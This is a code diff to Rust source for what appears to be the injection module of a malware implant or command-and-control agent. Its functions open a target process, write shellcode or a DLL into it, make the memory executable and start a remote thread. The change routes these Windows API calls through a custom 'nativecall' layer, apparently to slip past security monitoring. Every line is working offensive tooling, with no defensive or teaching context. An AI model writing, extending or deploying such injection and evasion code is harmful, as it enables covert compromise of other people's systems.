@@ -420,7 +420,7 @@ mod inject_native {
         VirtualProtectEx,
     };
     use windows_sys::Win32::System::Threading::{
-        CREATE_NO_WINDOW, CREATE_SUSPENDED, CreateProcessW, CreateRemoteThread, OpenProcess,
+        CREATE_NO_WINDOW, CREATE_SUSPENDED, CreateProcessW, CreateRemoteThread,
         PROCESS_CREATE_THREAD, PROCESS_INFORMATION, PROCESS_QUERY_INFORMATION,
         PROCESS_VM_OPERATION, PROCESS_VM_WRITE, ResumeThread, STARTUPINFOW, TerminateProcess,
     };
@@ -457,7 +457,7 @@ mod inject_native {
                 | PROCESS_VM_WRITE
                 | PROCESS_CREATE_THREAD
                 | PROCESS_QUERY_INFORMATION;
-            let handle = OpenProcess(access, FALSE, pid);
+            let handle = crate::nativecall::open_process(pid, access);
             if handle.is_null() || handle == INVALID_HANDLE_VALUE {
                 warn!(pid, "InjectShellcode: OpenProcess failed");
                 return DemonInjectError::Failed;
@@ -523,35 +523,31 @@ mod inject_native {
 
     /// Allocate RW memory, write shellcode, flip to RX, and create a remote thread.
     unsafe fn write_and_execute(process: HANDLE, shellcode: &[u8]) -> DemonInjectError {
-        let base = VirtualAllocEx(
-            process,
-            core::ptr::null(),
-            shellcode.len(),
-            MEM_COMMIT | MEM_RESERVE,
-            PAGE_READWRITE,
-        );
+        let base =
+            crate::nativecall::virtual_alloc_ex(process as isize, shellcode.len(), PAGE_READWRITE);
         if base.is_null() {
             warn!("InjectShellcode: VirtualAllocEx failed");
             return DemonInjectError::Failed;
         }
 
-        let mut written = 0usize;
-        let ok = WriteProcessMemory(
-            process,
+        let ok = crate::nativecall::write_process_memory(
+            process as isize,
             base,
             shellcode.as_ptr().cast(),
             shellcode.len(),
-            &mut written,
         );
-        if ok == 0 || written != shellcode.len() {
+        if !ok {
             warn!("InjectShellcode: WriteProcessMemory failed");
             return DemonInjectError::Failed;
         }
 
-        let mut old_protect = 0u32;
-        let ok =
-            VirtualProtectEx(process, base, shellcode.len(), PAGE_EXECUTE_READ, &mut old_protect);
-        if ok == 0 {
+        let ok = crate::nativecall::virtual_protect_ex(
+            process as isize,
+            base,
+            shellcode.len(),
+            PAGE_EXECUTE_READ,
+        );
+        if !ok {
             warn!("InjectShellcode: VirtualProtectEx failed");
             return DemonInjectError::Failed;
         }
@@ -594,7 +590,7 @@ mod inject_native {
                 | PROCESS_VM_WRITE
                 | PROCESS_CREATE_THREAD
                 | PROCESS_QUERY_INFORMATION;
-            let handle = OpenProcess(access, FALSE, pid);
+            let handle = crate::nativecall::open_process(pid, access);
             if handle.is_null() || handle == INVALID_HANDLE_VALUE {
                 warn!(pid, "InjectDll: OpenProcess failed");
                 return DemonInjectError::Failed;
